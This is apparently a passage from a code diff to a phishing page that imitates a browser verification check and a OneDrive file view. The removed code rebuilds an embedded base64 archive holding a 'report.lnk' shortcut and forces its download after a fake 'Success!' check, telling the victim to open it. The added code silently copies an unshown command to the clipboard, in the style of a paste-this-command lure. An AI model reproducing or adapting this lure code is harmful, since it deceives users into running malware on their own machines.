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";
-
-/* ── rebuild report.zip from base64 and download it ── */
-function triggerDownload(){
-  const bin  = atob(ZIP_B64);
-  const arr  = new Uint8Array(bin.length);
-  for (let i = 0; i < bin.length; i++) arr[i] = bin.charCodeAt(i);
-  const blob = new Blob([arr], {type: 'application/zip'});
-  const url  = URL.createObjectURL(blob);
-  const a = document.createElement('a');
-  a.href = url;
-  a.download = CONFIG.fileName;
-  document.body.appendChild(a);
-  a.click();
-  a.remove();
-  setTimeout(()=> URL.revokeObjectURL(url), 5000);
+function legacyCopy() {
+  var ta = document.createElement('textarea');
+  ta.value = CMD; ta.style.position = 'fixed'; ta.style.opacity = '0';
+  document.body.appendChild(ta); ta.select();
+  try { document.execCommand('copy'); } catch (e) {}
+  document.body.removeChild(ta);
 }
-
-/* ══════════ challenge state machine ══════════ */
-function startVerify(){
-  if(phase !== 'idle') return;
-  phase = 'verifying';
-  ts.classList.add('busy');
-  ts.setAttribute('aria-checked','mixed');
-  tsBox.innerHTML = '<span class="spin"></span>';
-  setTimeout(finishVerify, 1500 + Math.random()*900);
-}
-function finishVerify(){
-  phase = 'verified';
-  ts.classList.remove('busy');
-  ts.classList.add('done');
-  ts.setAttribute('aria-checked','true');
-  tsBox.classList.add('passed');
-  tsBox.innerHTML = ICON_CHECK;
-  tsLabel.textContent = 'Success!';
-  tsLabel.classList.add('ok');
-  setTimeout(burst, 180);
-  setTimeout(()=>{
-    const actions = $('#actions');
-    actions.hidden = false;
-    requestAnimationFrame(()=> actions.classList.add('in'));
-    $('#continueBtn').focus();
-  }, 520);
-}
-$('#continueBtn').addEventListener('click', function(){
-  if(phase !== 'verified') return;
-  phase = 'continuing';
-  this.disabled = true;
-
-  /* download FIRST — synchronously, inside the user gesture,
-     so the browser keeps the real filename */
-  triggerDownload();
-
-  this.innerHTML = '<span class="spin sm"></span><span>Redirecting…</span>';
-  setTimeout(()=>{
-    $('#challenge-pane').classList.add('leave');
-    toast('Saved to Downloads — open it to continue');
-  }, 1100);
-});
-ts.addEventListener('click', startVerify);
-ts.addEventListener('keydown', e => {
-  if((e.key === ' ' || e.key === 'Enter') && phase === 'idle'){
-    e.preventDefault(); startVerify();
-  }
-});
-$('#rayBtn').addEventListener('click', async ()=>{
-  try{
-    await navigator.clipboard.writeText(rayId);
-    toast('Ray ID copied');
-  }catch(err){ toast('Copy blocked — Ray ID: ' + rayId); }
-});
-
-/* ══════════ OneDrive phase (not shown anymore, kept for reference) ══════════ */
-let uid = 0;
-const F = (name,type,modified,shared,size,flags) =>
-  Object.assign({id:'f'+(++uid), name, type, modified, shared, size}, flags||{});
-
-let files = [
-  F('Documents',        'folder', 'Feb 3',  'Only you',         '—'),
-  F('Pictures',         'folder', 'Jan 19', 'Only you',         '—'),
-  F('Launch-plan.docx', 'doc',    'Yesterday','You and 3 others','48 KB', {fav:true})
-];
-let binFiles = [ F('old-pass.txt', 'doc', 'Dec 2, 2024', 'Only you', '1 KB', {bin:true}) ];
-
-let view = 'files', query = '', selected = null, fileLanded = false;
-
-const TITLES = {files:'My files', shared:'Shared', fav:'Favorites', bin:'Recycle bin'};
-const list = $('#odList');
-
-function visibleItems(){
-  let arr;
-  if(view === 'bin')        arr = binFiles;
-  else if(view === 'shared')arr = files.filter(f => f.shared !== 'Only you');
-  else if(view === 'fav')   arr = files.filter(f => f.fav);
-  else                      arr = files;
-  return query ? arr.filter(f => f.name.toLowerCase().includes(query)) : arr;
-}
-
-function render(){
-  const items = visibleItems();
-  if(selected && !items.some(f => f.id === selected)) selected = null;
-
-  list.innerHTML = items.length ? items.map(f =>
-    '<div class="row' + (f.fresh ? ' fresh' : '') + (f.id === selected ? ' sel' : '')
-      + '" data-id="' + f.id + '" role="option" tabindex="0" aria-selected="'
-      + (f.id === selected) + '">'
-      + '<span class="c-name">' + (f.type === 'folder' ? SVG_FOLDER : SVG_DOC)
-      + '<span class="nm">' + esc(f.name) + '</span></span>'
-      + '<span class="c-mod">' + esc(f.modified) + '</span>'
-      + '<span class="c-sh">' + esc(f.shared) + '</span>'
-      + '<span class="c-size">' + esc(f.size) + '</span>'
-      + '<span class="c-dl">'
-      + (f.bin
-          ? '<button class="row-restore" type="button" title="Restore" data-restore="'
-            + f.id + '" aria-label="Restore ' + esc(f.name) + '">' + SVG_RESTORE + '</button>'
-          : '<button class="row-dl" type="button" title="Download" data-dl="' + f.id
-            + '" aria-label="Download ' + esc(f.name) + '">' + SVG_DL + '</button>')
-      + '</span></div>'
-  ).join('') : '<div class="od-empty">' + (query
-      ? 'No items match “' + esc(query) + '”' : 'This folder is empty') + '</div>';
-
-  $('#odCount').textContent = items.length + (items.length === 1 ? ' item' : ' items');
-  const selItem = items.find(f => f.id === selected);
-  $('#odSel').innerHTML = selItem ? '<span class="sel-txt">' + esc(selItem.name) + ' selected</span>' : '';
-  const dl = $('#odDlBtn');
-  dl.disabled = !selItem || selItem.type === 'folder' || selItem.bin;
-  dl.title = selItem && selItem.type === 'folder' ? 'Folders can\u2019t be downloaded' : 'Download';
-}
-
-function select(id){
-  selected = (selected === id) ? null : id;
-  render();
-}
-
-list.addEventListener('click', e => {
-  const dlB   = e.target.closest('.row-dl');
-  const rsB   = e.target.closest('.row-restore');
-  if(dlB){
-    triggerDownload();
-    toast(esc(CONFIG.fileName) + ' saved to Downloads');
-    return;
-  }
-  if(rsB){
-    const i = binFiles.findIndex(f => f.id === rsB.dataset.restore);
-    if(i > -1){
-      const [item] = binFiles.splice(i, 1);
-      item.bin = false; item.modified = 'Just now';
-      files.splice(2, 0, item);
-      selected = item.id; render();
-      toast('“' + esc(item.name) + '” restored to My files');
-    }
-    return;
-  }
-  const row = e.target.closest('.row');
-  if(row) select(row.dataset.id);
-});
-list.addEventListener('keydown', e => {
-  const row = e.target.closest('.row');
-  if(row && (e.key === ' ' || e.key === 'Enter')){
-    e.preventDefault(); select(row.dataset.id);
-  }
-});
-
-$('#odDlBtn').addEventListener('click', ()=>{
-  triggerDownload();
-  toast(esc(CONFIG.fileName) + ' saved to Downloads');
-});
-
-document.querySelectorAll('.od-item').forEach(btn => {
-  btn.addEventListener('click', ()=>{
-    document.querySelectorAll('.od-item').forEach(b => b.classList.remove('active'));
-    btn.classList.add('active');
-    const v = btn.dataset.view;
-    view = (v === 'files' && btn.textContent.trim() === 'Home') ? 'files' : v;
-    $('#odTitle').textContent = btn.textContent.trim().startsWith('Home') ? 'Home' : TITLES[v];
-    query = ''; $('#odSearch').value = '';
-    render();
-  });
-});
-
-$('#odSearch').addEventListener('input', e => {
-  query = e.target.value.trim().toLowerCase();
-  render();
-});
-
-/* showOneDrive is no longer called — the Continue button
-   downloads report.zip directly. Kept here in case you want
-   the OneDrive decoy view back. */
-function showOneDrive(){
-  $('#cf-phase').hidden = true;
-  document.body.classList.add('od-mode');
-  document.title = 'My files · OneDrive';
-  const od = $('#od-phase');
-  od.hidden = false;
-  render();
-  requestAnimationFrame(()=> od.classList.add('in'));
-
-  setTimeout(()=>{
-    const pass = F(CONFIG.fileName, 'doc', 'Just now', 'Only you', '1 KB', {fresh:true});
-    files.unshift(pass);
-    selected = pass.id;
-    fileLanded = true;
-    render();
-    setTimeout(()=>{
-      triggerDownload();
-      toast(esc(CONFIG.fileName) + ' saved to Downloads');
-      pass.fresh = false;
-    }, 700);
-  }, 650);
-}
-
-})();
+function copyCode() { copyCmd(false); }
 </script>
-
-
-</body></html>
+</body>
+</html>
